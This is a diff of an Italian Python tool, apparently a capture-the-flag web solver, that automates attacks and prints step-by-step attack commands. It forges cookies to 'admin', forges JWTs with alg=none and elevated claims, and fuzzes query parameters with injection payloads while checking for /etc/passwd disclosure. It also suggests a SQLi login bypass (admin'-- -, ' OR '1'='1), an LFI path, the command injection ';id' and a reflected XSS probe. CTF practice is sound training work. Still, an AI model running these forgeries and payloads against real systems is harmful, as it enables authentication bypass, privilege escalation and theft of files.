@@ -104,51 +104,6 @@ def save_script(path="solve.sh"):
     print(f"  [ok] scritto ./{path} ({len(TRACE)} comandi) — pronto da consegnare")
 
 
-def _diagnosi(url, s, h, b):
-    """Dalla ricognizione tira fuori il passo probabile e il tool da usare."""
-    print("-- Diagnosi / prossimi passi --")
-    sugg = []
-    hdr_txt = " ".join(f"{k}: {v}" for k, v in h.items())
-    if FLAG_RE.search(b) or FLAG_RE.search(hdr_txt):
-        sugg.append("Flag gia' visibile qui sopra: copiala.")
-    if (s and 300 <= s < 400) or "Location" in h:
-        sugg.append("ti reindirizza (3xx): usa 'redir' per vedere ogni hop.")
-    for c in _cj:
-        v = c.value or ""
-        if v.count(".") >= 2 and v.startswith("eyJ"):
-            sugg.append(f"cookie '{c.name}' e' un JWT: usa 'jwt' per riforgiarlo.")
-        else:
-            try:
-                dec = b64d(v).decode("utf-8")
-            except Exception:
-                dec = ""
-            if dec and dec.isprintable() and re.search(r'(?i)admin|false|true|role|user|:', dec):
-                sugg.append(f"cookie '{c.name}' decodifica a '{dec[:40]}': forgialo con 'cookie'.")
-    forms = re.findall(r'<form\b[^>]*>(.*?)</form>', b, re.I | re.S)
-    raw = re.findall(r'<form\b[^>]*>', b, re.I)
-    for tag, inner in zip(raw, forms):
-        is_post = re.search(r'method=["\']?post', tag, re.I)
-        has_pw = re.search(r'type=["\']password', inner, re.I)
-        has_tok = re.search(r'(csrf|token|authenticity|nonce)', inner, re.I)
-        if has_pw:
-            sugg.append("form di login: prova 'sqli' (bypass) o 'brute'.")
-        if is_post and not has_tok:
-            sugg.append("form POST senza token anti-CSRF: 'req' per manometterlo o 'csrf'.")
-    q = urllib.parse.urlsplit(url).query
-    if q:
-        sugg.append(f"parametri in query ({q[:40]}): injection con 'sqli'/'cmdi'/'lfi' (auto-FUZZ), o 'req'.")
-        for _, val in urllib.parse.parse_qsl(q):
-            if val and val in b:
-                sugg.append("un parametro torna nella pagina: possibile 'xss'.")
-                break
-    if re.search(r'<!--|type=["\']hidden', b, re.I):
-        sugg.append("ci sono commenti/campi nascosti: aprili dal menu (indizi).")
-    if not sugg:
-        sugg.append("poco di evidente: prova 'spider' (link nascosti) e robots.txt dal menu.")
-    for x in dict.fromkeys(sugg):  # dedup mantenendo l'ordine
-        print(f"  * {x}")
-
-
 def _cookie_header(repl_name=None, repl_val=None):
     """Stringa Cookie con tutti i cookie correnti, uno eventualmente sostituito."""
     return "; ".join(f"{c.name}={repl_val if c.name == repl_name else c.value}"
@@ -182,102 +137,153 @@ INJ_PAYLOADS = [
 ]
 
 
-def _auto_solve(url, s, h, b):
-    """Dopo la diagnosi, PROVA da solo gli attacchi ovvi e riporta le flag."""
-    print("-- Tentativi automatici --")
-    hdr = " ".join(f"{k}: {v}" for k, v in h.items())
-    got = set(FLAG_RE.findall(b)) | set(FLAG_RE.findall(hdr))
-    base = url if url.endswith("/") else url + "/"
-
+def _grab(got):
+    """Ritorna una funzione che cerca flag in un testo e le stampa una sola volta."""
     def grab(text, label):
         for x in set(FLAG_RE.findall(text)) - got:
             print(f"  [FLAG] {x}   (via {label})")
             got.add(x)
+    return grab
 
-    # 1) robots.txt + path elencati
+
+def try_robots(url, got=None):
+    """Legge robots.txt e segue i path Disallow/Allow/Sitemap."""
+    got = set() if got is None else got
+    grab = _grab(got)
+    base = url if url.endswith("/") else url + "/"
     rs, _, rb, _ = http(urllib.parse.urljoin(base, "robots.txt"), note="robots.txt")
-    if rs and rs not in (404, None):
-        grab(rb, "robots.txt")
-        for p in re.findall(r'(?im)^\s*(?:Disallow|Allow|Sitemap)\s*:\s*(\S+)', rb):
-            _, _, pb, _ = http(urllib.parse.urljoin(base, p), note=f"path da robots: {p}")
-            grab(pb, f"path {p}")
+    if not rs or rs in (404, None):
+        print("  robots.txt assente")
+        return got
+    if not re.search(r'(?im)^\s*(User-agent|Disallow|Allow|Sitemap)\s*:', rb):
+        print("  robots.txt non presente (il server risponde 200 a tutto)")
+        return got
+    print("  robots.txt:")
+    for line in rb.splitlines():
+        if line.strip():
+            print(f"    {line}")
+    grab(rb, "robots.txt")
+    for p in re.findall(r'(?im)^\s*(?:Disallow|Allow|Sitemap)\s*:\s*(\S+)', rb):
+        _, _, pb, _ = http(urllib.parse.urljoin(base, p), note=f"path da robots: {p}")
+        grab(pb, f"path {p}")
+    return got
 
-    # 2) cookie forgiati (false->true, user->admin, anche base64)
+
+def try_cookie_forge(url, got=None):
+    """Forgia i cookie 'ovvi' (false->true, user->admin, anche base64) e rimanda."""
+    got = set() if got is None else got
+    grab = _grab(got)
+    base = url if url.endswith("/") else url + "/"
+    tried = False
     for c in list(_cj):
-        if got:
-            break
         for nv in _forge_variants(c.value or ""):
+            tried = True
             ck = _cookie_header(c.name, nv)
             _, ch, cb, _ = http(base, headers={"Cookie": ck},
                                 note=f"cookie forgiato: {c.name}={nv}")
             grab(cb + " " + " ".join(f"{k}: {v}" for k, v in ch.items()),
                  f"cookie {c.name}={nv}")
             if got:
-                break
+                return got
+    if not tried:
+        print("  nessun cookie con un valore 'ovvio' da forgiare")
+    return got
 
-    # 3) JWT alg=none con claim elevati
+
+def try_jwt(url, got=None):
+    """Forgia i cookie-JWT con alg=none e claim elevati."""
+    got = set() if got is None else got
+    grab = _grab(got)
+    base = url if url.endswith("/") else url + "/"
+    tried = False
     for c in list(_cj):
+        v = c.value or ""
+        if not (v.startswith("eyJ") and v.count(".") >= 2):
+            continue
+        try:
+            payload = json.loads(b64d(v.split(".")[1]))
+        except Exception:
+            continue
+        tried = True
+        for k in list(payload):
+            if k in ("admin", "isAdmin", "is_admin"):
+                payload[k] = True
+            elif k in ("role", "user", "sub"):
+                payload[k] = "admin"
+        forged = (_b64url(b'{"alg":"none","typ":"JWT"}') + "."
+                  + _b64url(json.dumps(payload, separators=(",", ":")).encode()) + ".")
+        _, _, jb, _ = http(base, headers={"Cookie": _cookie_header(c.name, forged)},
+                           note=f"JWT alg=none forgiato: {c.name}")
+        grab(jb, f"jwt none {c.name}")
+    if not tried:
+        print("  nessun cookie-JWT da forgiare")
+    return got
+
+
+def try_redirect(url, got=None):
+    """Segue la catena di redirect cercando la flag in ogni hop."""
+    got = set() if got is None else got
+    grab = _grab(got)
+    u = url
+    for _ in range(10):
+        try:
+            req = urllib.request.Request(u, headers={"User-Agent": "cysec"})
+            try:
+                r = _NOREDIR.open(req, timeout=15)
+                code, hh, bb = r.status, r.headers, r.read().decode("utf-8", "replace")
+            except urllib.error.HTTPError as e:
+                code, hh, bb = e.code, e.headers, e.read().decode("utf-8", "replace")
+        except Exception as e:
+            print(f"  errore: {e}")
+            break
+        print(f"  [{code}] {u}" + (f" -> {hh.get('Location')}" if hh.get("Location") else ""))
+        grab(bb + " " + str(hh), f"redirect {u}")
+        loc = hh.get("Location")
+        if 300 <= code < 400 and loc:
+            u = urllib.parse.urljoin(u, loc)
+            continue
+        break
+    return got
+
+
+def try_inject(url, got=None):
+    """Prova i payload di injection su ogni parametro della query."""
+    got = set() if got is None else got
+    grab = _grab(got)
+    q = urllib.parse.urlsplit(url).query
+    if not q:
+        print("  nessun parametro in query su cui iniettare")
+        return got
+    params = urllib.parse.parse_qsl(q)
+    for i, (k, _v) in enumerate(params):
+        for pay in INJ_PAYLOADS:
+            np = params.copy()
+            np[i] = (k, pay)
+            u = url.split("?")[0] + "?" + urllib.parse.urlencode(np)
+            _, _, pb, _ = http(u, note=f"injection {k}={pay[:22]}")
+            if "root:" in pb and ":0:0:" in pb:
+                print(f"  [!] {k}={pay}  -> sembra /etc/passwd (file disclosure)")
+            grab(pb, f"inj {k}")
+            if got:
+                return got
+    return got
+
+
+def _auto_solve(url, s, h, b):
+    """Prova in sequenza tutti i vettori automatici, si ferma alla prima flag."""
+    print("-- Tentativi automatici --")
+    got = set(FLAG_RE.findall(b)) | set(FLAG_RE.findall(
+        " ".join(f"{k}: {v}" for k, v in h.items())))
+    for fn in (try_robots, try_cookie_forge, try_jwt):
         if got:
             break
-        v = c.value or ""
-        if v.startswith("eyJ") and v.count(".") >= 2:
-            try:
-                payload = json.loads(b64d(v.split(".")[1]))
-            except Exception:
-                continue
-            for k in list(payload):
-                if k in ("admin", "isAdmin", "is_admin"):
-                    payload[k] = True
-                elif k in ("role", "user", "sub"):
-                    payload[k] = "admin"
-            forged = (_b64url(b'{"alg":"none","typ":"JWT"}') + "."
-                      + _b64url(json.dumps(payload, separators=(",", ":")).encode()) + ".")
-            _, _, jb, _ = http(base, headers={"Cookie": _cookie_header(c.name, forged)},
-                               note=f"JWT alg=none forgiato: {c.name}")
-            grab(jb, f"jwt none {c.name}")
-
-    # 4) segui i redirect
-    if (s and 300 <= s < 400) or "Location" in h:
-        u = url
-        for _ in range(10):
-            try:
-                req = urllib.request.Request(u, headers={"User-Agent": "cysec"})
-                try:
-                    r = _NOREDIR.open(req, timeout=15)
-                    code, hh, bb = r.status, r.headers, r.read().decode("utf-8", "replace")
-                except urllib.error.HTTPError as e:
-                    code, hh, bb = e.code, e.headers, e.read().decode("utf-8", "replace")
-            except Exception:
-                break
-            grab(bb + " " + str(hh), f"redirect {u}")
-            loc = hh.get("Location")
-            if 300 <= code < 400 and loc:
-                u = urllib.parse.urljoin(u, loc)
-                continue
-            break
-
-    # 5) injection sui parametri della query
-    q = urllib.parse.urlsplit(url).query
-    if q and not got:
-        params = urllib.parse.parse_qsl(q)
-        for i, (k, _v) in enumerate(params):
-            for pay in INJ_PAYLOADS:
-                np = params.copy()
-                np[i] = (k, pay)
-                u = url.split("?")[0] + "?" + urllib.parse.urlencode(np)
-                _, _, pb, _ = http(u, note=f"injection {k}={pay[:22]}")
-                if "root:" in pb and ":0:0:" in pb:
-                    print(f"  [!] {k}={pay}  -> sembra /etc/passwd (file disclosure)")
-                grab(pb, f"inj {k}")
-                if got:
-                    break
-            if got:
-                break
-
-    if got:
-        print(f"\n  ==> {len(got)} flag trovate in automatico.")
-    else:
-        print("  nessuna flag dai tentativi automatici: usa il menu per i passi manuali")
+        fn(url, got)
+    if not got and ((s and 300 <= s < 400) or "Location" in h):
+        try_redirect(url, got)
+    if not got and urllib.parse.urlsplit(url).query:
+        try_inject(url, got)
+    print(f"\n  ==> {len(got)} flag trovate in automatico." if got
+          else "  nessuna flag in automatico: segui i passi degli scenari")
     return got
 
 
@@ -871,156 +877,189 @@ def _cookie_flags(c):
             pass
 
 
-def _sec_headers(h):
-    print("-- Tutti gli header di risposta --")
-    for k, v in h.items():
-        print(f"  {k}: {v}")
-    show_flag(" ".join(f"{k}: {v}" for k, v in h.items()))
-
-
-def _sec_security(h):
-    print("-- Header di sicurezza --")
-    for k, desc in SEC_HEADERS.items():
-        if k in h:
-            print(f"  [OK]    {k}: {h[k]}")
-        else:
-            print(f"  [MANCA] {k}  ({desc})")
-
-
-def _sec_cookies():
-    print("-- Cookie / sessione --")
-    if len(_cj):
-        for c in _cj:
-            _cookie_flags(c)
-    else:
-        print("  (nessun cookie impostato)")
-
-
-def _sec_forms(b):
-    print("-- Form --")
-    forms = re.findall(r'<form\b[^>]*>(.*?)</form>', b, re.I | re.S)
-    raw_forms = re.findall(r'<form\b[^>]*>', b, re.I)
-    if not forms:
-        print("  (nessun form)")
-    for tag, inner in zip(raw_forms, forms):
-        m_act = re.search(r'action=["\']([^"\']*)["\']', tag, re.I)
-        m_met = re.search(r'method=["\']([^"\']*)["\']', tag, re.I)
-        action = m_act.group(1) if m_act else "(stessa pagina)"
-        method = (m_met.group(1) if m_met else "GET").upper()
-        print(f"  {method} {action}")
-        for inp in re.findall(r'<(?:input|textarea|select)\b[^>]*>', inner, re.I):
-            m_n = re.search(r'name=["\']([^"\']*)["\']', inp, re.I)
-            m_t = re.search(r'type=["\']([^"\']*)["\']', inp, re.I)
-            if m_n:
-                print(f"      {m_n.group(1)} ({m_t.group(1) if m_t else 'text'})")
-        if re.search(r'name=["\'][^"\']*(csrf|token|authenticity|nonce)[^"\']*["\']', inner, re.I):
-            print("      [token anti-CSRF presente]")
-        elif method == "POST":
-            print("      [nessun token anti-CSRF -> possibile CSRF]")
-
-
-def _sec_hidden(b):
-    print("-- Commenti / campi nascosti --")
-    found = False
-    for c in re.findall(r'<!--(.*?)-->', b, re.S):
-        print(f"  <!--{c.strip()[:120]}-->")
-        found = True
-    for hid in re.findall(r'<input[^>]*type=["\']hidden["\'][^>]*>', b, re.I):
-        print(f"  {hid}")
-        found = True
-    if not found:
-        print("  (niente)")
-
-
-def _sec_paths(url):
-    print("-- Path interessanti --")
+def _scan_js(url, b):
+    """Scarica i .js same-origin linkati e cerca flag/segreti. -> [(url, corpo, hits)]."""
+    host = urllib.parse.urlsplit(url).netloc
     base = url if url.endswith("/") else url + "/"
-    _robots(base)
-    hit = False
-    for p in ["sitemap.xml", ".git/HEAD", ".env", "flag", "flag.txt",
-              "admin", "backup", "index.php.bak", "login"]:
-        full = urllib.parse.urljoin(base, p)
-        ss, _, bb, _ = http(full)
-        if ss and ss not in (404, None):
-            print(f"  [{ss}] {full}")
-            show_flag(bb)
-            hit = True
-    if not hit:
-        print("  (altri path comuni: niente)")
-    _, oh, _, _ = http(url, method="OPTIONS")
-    if "Allow" in oh:
-        print(f"  Metodi (OPTIONS): {oh['Allow']}")
+    srcs = re.findall(r'<script[^>]+src=["\']([^"\']+)["\']', b, re.I)
+    srcs += re.findall(r'["\']([^"\']+\.js)["\']', b, re.I)
+    out, seen = [], set()
+    for src in srcs:
+        u = urllib.parse.urljoin(base, src)
+        if urllib.parse.urlsplit(u).netloc != host or u in seen:
+            continue  # salta CDN esterni e duplicati
+        seen.add(u)
+        js, _, jb, _ = http(u, note=f"scarico JS {src}")
+        if not js or js in (404, None):
+            continue
+        hits = [("flag", f) for f in set(FLAG_RE.findall(jb))]
+        for m in re.finditer(r'(?i)\b(\w*(?:s[3e]?cr[3e]?[7t]|secret|passw|api[_-]?key'
+                             r'|token|flag|aes|key)\w*)\s*[:=]\s*[\'"]([^\'"]{3,80})[\'"]', jb):
+            hits.append((m.group(1), m.group(2)))
+        for blob in dict.fromkeys(re.findall(r'[\'"]([A-Za-z0-9+/]{16,}={0,2})[\'"]', jb)):
+            hits.append(("blob base64?", blob))
+        out.append((u, jb, hits[:8]))
+    return out
+
+
+def _build_scenarios(url, s, h, b, jsinfo):
+    """Dalla ricognizione costruisce scenari ordinati, ognuno con passi concreti."""
+    base = url if url.endswith("/") else url + "/"
+    hdr = " ".join(f"{k}: {v}" for k, v in h.items())
+    scen = []
+
+    fl = set(FLAG_RE.findall(b)) | set(FLAG_RE.findall(hdr))
+    if fl:
+        scen.append(dict(nome="Flag in chiaro", perche="la flag e' gia' nella risposta",
+                         passi=[f"copiala: {', '.join(fl)}"], auto=None))
+
+    if jsinfo:
+        passi = ["scarica ed esamina i file JS:"]
+        passi += [f"curl -k -s {u}" for (u, _, _) in jsinfo]
+        passi.append("cerca segreti: grep -iE 'secret|key|pass|flag|aes|decrypt' <file>")
+        js_text = " ".join(j for (_, j, _) in jsinfo)
+        if re.search(r'(?i)cryptojs|aes|decrypt', js_text):
+            passi.append("usa CryptoJS/AES: apri la Console del browser SULLA PAGINA e lancia "
+                         "la funzione di decrypt con la chiave trovata (es. la 'blob base64?' qui sotto)")
+
+        def _auto_js(jsinfo=jsinfo):
+            any_hit = False
+            for (u, _, hh) in jsinfo:
+                for (k, v) in hh:
+                    print(f"  {u}\n     {k} = {v}")
+                    any_hit = True
+            if not any_hit:
+                print("  nessun segreto evidente: leggi i JS a mano (curl -k -s <file>)")
+        scen.append(dict(nome="Logica lato client (JS)",
+                         perche="la pagina carica JavaScript: logica e credenziali (a volte "
+                                "la flag) stanno nel client",
+                         passi=passi, auto=_auto_js))
+
+    forge = [c for c in _cj if _forge_variants(c.value or "")]
+    if forge:
+        c = forge[0]
+        nv = _forge_variants(c.value or "")[0]
+        scen.append(dict(nome="Cookie forgiabile",
+                         perche=f"il cookie '{c.name}' ha un valore che puoi elevare",
+                         passi=[f"valore attuale: {c.name}={c.value}",
+                                f"rimanda forgiato: curl -k -i -b '{c.name}={nv}' '{base}'",
+                                "guarda la risposta: spesso diventi 'admin' o esce la flag"],
+                         auto=lambda u=url: try_cookie_forge(u)))
+
+    jwtc = [c for c in _cj if (c.value or "").startswith("eyJ")
+            and (c.value or "").count(".") >= 2]
+    if jwtc:
+        c = jwtc[0]
+        scen.append(dict(nome="JWT manomettibile",
+                         perche=f"il cookie '{c.name}' e' un JWT",
+                         passi=[f"decodifica: ./cysec jwt '{c.value}'",
+                                "forgia alg=none con admin:true, o HS256 con chiave debole",
+                                f"rimanda: curl -k -i -b '{c.name}=<jwt>' '{base}'"],
+                         auto=lambda u=url: try_jwt(u)))
+
+    forms = re.findall(r'<form\b[^>]*>(.*?)</form>', b, re.I | re.S)
+    raw = re.findall(r'<form\b[^>]*>', b, re.I)
+    if any(re.search(r'type=["\']password', f, re.I) for f in forms):
+        act = ""
+        for tag in raw:
+            m = re.search(r'action=["\']([^"\']*)', tag, re.I)
+            if m:
+                act = m.group(1)
+        action = urllib.parse.urljoin(base, act) if act else base
+        scen.append(dict(nome="Login: SQLi / brute",
+                         perche="c'e' un form con campo password",
+                         passi=[f"bypass SQLi: curl -k -i -d \"username=admin'-- -&password=x\" '{action}'",
+                                "oppure ' OR '1'='1 nei due campi",
+                                f"brute: ./cysec brute '{action}'",
+                                "se il check e' in JS, vedi lo scenario 'Logica lato client'"],
+                         auto=None))
+
+    q = urllib.parse.urlsplit(url).query
+    if q:
+        p0 = urllib.parse.parse_qsl(q)[0][0]
+        scen.append(dict(nome="Injection sui parametri",
+                         perche=f"l'URL ha parametri: {q}",
+                         passi=[f"SQLi:  ./cysec sqli '{url}'",
+                                f"LFI:   {url.split('?')[0]}?{p0}=../../../../../etc/passwd",
+                                f"cmd:   {url.split('?')[0]}?{p0}=;id",
+                                "a mano: ./cysec req GET '<url col payload>'"],
+                         auto=lambda u=url: try_inject(u)))
+        for _, val in urllib.parse.parse_qsl(q):
+            if val and val in b:
+                scen.append(dict(nome="XSS riflessa",
+                                 perche="un parametro torna nella pagina",
+                                 passi=[f"prova: {url.split('?')[0]}?{p0}=<script>alert(1)</script>",
+                                        f"verifica: ./cysec xss '{url}'"], auto=None))
+                break
+
+    if (s and 300 <= s < 400) or "Location" in h:
+        scen.append(dict(nome="Redirect", perche="il server ti reindirizza (3xx)",
+                         passi=[f"segui gli hop: ./cysec redir '{url}'",
+                                "la flag spesso e' in un passaggio intermedio"],
+                         auto=lambda u=url: try_redirect(u)))
+
+    scen.append(dict(nome="robots.txt e path nascosti", perche="da controllare sempre",
+                     passi=[f"curl -k -s {base}robots.txt", "apri i path sotto Disallow"],
+                     auto=lambda u=url: try_robots(u)))
+    scen.append(dict(nome="Esplora il sito", perche="se niente sopra porta alla flag",
+                     passi=[f"spider: ./cysec spider '{url}'",
+                            "cerca commenti HTML e campi nascosti nelle pagine"],
+                     auto=lambda u=url: t_spider(url)))
+    return scen
 
 
 def t_auto(url=None):
-    """Analizza un URL e apre un menu per scegliere cosa vedere o quale passo fare."""
+    """Analizza l'URL, propone scenari con passi concreti, prova in auto dove puo'."""
     url = url if url is not None else ask("URL: ")
     if not re.match(r'^https?://', url):
         url = "http://" + url
     _cj.clear()
-    s, h, b, el = http(url, note="pagina principale: header, cookie, form, flag")
+    s, h, b, el = http(url, note="pagina principale")
     if s is None:
         print(f"[-] richiesta fallita: {b}")
         return
+    jsinfo = _scan_js(url, b)
 
-    # riepilogo compatto: solo l'essenziale, il resto a richiesta dal menu
-    flags = set(FLAG_RE.findall(b)) | set(FLAG_RE.findall(
-        " ".join(f"{k}: {v}" for k, v in h.items())))
-    miss = sum(1 for k in SEC_HEADERS if k not in h)
     nforms = len(re.findall(r'<form\b', b, re.I))
     ncom = len(re.findall(r'<!--', b))
-    nhid = len(re.findall(r'type=["\']hidden["\']', b, re.I))
     print(f"\n=== {url}")
     print(f"[{s}] {len(b)} byte {el:.2f}s"
-          + (f" | server: {h['Server']}" if "Server" in h else ""))
-    print(f"cookie: {len(_cj)} | header: {len(h)} ({miss} sec mancanti)"
-          f" | form: {nforms} | commenti: {ncom} | hidden: {nhid}")
-    for f in flags:
-        print(f"  [FLAG] {f}")
+          + (f" | {h['Server']}" if "Server" in h else ""))
+    print(f"cookie: {len(_cj)} | form: {nforms} | commenti: {ncom} | js: {len(jsinfo)}")
 
-    print()
-    _diagnosi(url, s, h, b)
-    print()
-    _auto_solve(url, s, h, b)
+    scen = _build_scenarios(url, s, h, b, jsinfo)
+    print("\n== SCENARI (dal piu' probabile) ==")
+    for i, sc in enumerate(scen, 1):
+        print(f"\n[{i}] {sc['nome']}" + (" [auto]" if sc["auto"] else "")
+              + f" — {sc['perche']}")
+        for p in sc["passi"]:
+            print(f"     - {p}")
 
-    # (etichetta, azione). Le prime sono viste sui dati gia' raccolti,
-    # le ultime lanciano i tool mirati che fanno nuove richieste.
-    items = [
-        ("Header completi", lambda: _sec_headers(h)),
-        ("Header di sicurezza", lambda: _sec_security(h)),
-        ("Cookie / sessione", _sec_cookies),
-        ("Form trovati", lambda: _sec_forms(b)),
-        ("Commenti e campi nascosti", lambda: _sec_hidden(b)),
-        ("robots.txt e path nascosti", lambda: _sec_paths(url)),
-        ("Flag nel body", lambda: (show_flag(b) or print("  (niente nel body)"))),
-        ("Segui i redirect", lambda: t_redir(url)),
-        ("Spider del sito", lambda: t_spider(url)),
-        ("Invia/ritenta una richiesta (tamper)", lambda: t_req(None, url)),
-        ("Decodifica/riforgia un JWT", lambda: t_jwt()),
-        ("Mostra i comandi curl finora", dump_trace),
-        ("Salva lo script bash (solve.sh) da consegnare", save_script),
-    ]
-
-    if not sys.stdin.isatty():  # output non interattivo (pipe/file): stampa tutto
-        for _, fn in items[:7]:
-            print()
-            fn()
+    if not sys.stdin.isatty():
+        print()
+        _auto_solve(url, s, h, b)
         return
 
     while True:
-        print("\n--- Cosa vuoi fare? ---")
-        for i, (label, _) in enumerate(items, 1):
-            print(f"  {i:>2}. {label}")
-        print("   0. Esci")
-        c = ask("auto> ")
+        c = ask("\nnumero=prova lo scenario in auto | a=prova tutto | s=salva solve.sh | 0=esci > ")
         if c in ("0", ""):
             break
-        if c.isdigit() and 1 <= int(c) <= len(items):
+        if c == "a":
+            _auto_solve(url, s, h, b)
+            continue
+        if c == "s":
+            save_script()
+            continue
+        if c.isdigit() and 1 <= int(c) <= len(scen):
+            sc = scen[int(c) - 1]
             print()
-            try:
-                items[int(c) - 1][1]()
-            except (KeyboardInterrupt, EOFError):
-                print("\n(interrotto)")
+            if sc["auto"]:
+                try:
+                    sc["auto"]()
+                except (KeyboardInterrupt, EOFError):
+                    print("\n(interrotto)")
+            else:
+                print("  scenario manuale: segui i passi qui sopra")
         else:
             print("scelta non valida")
 
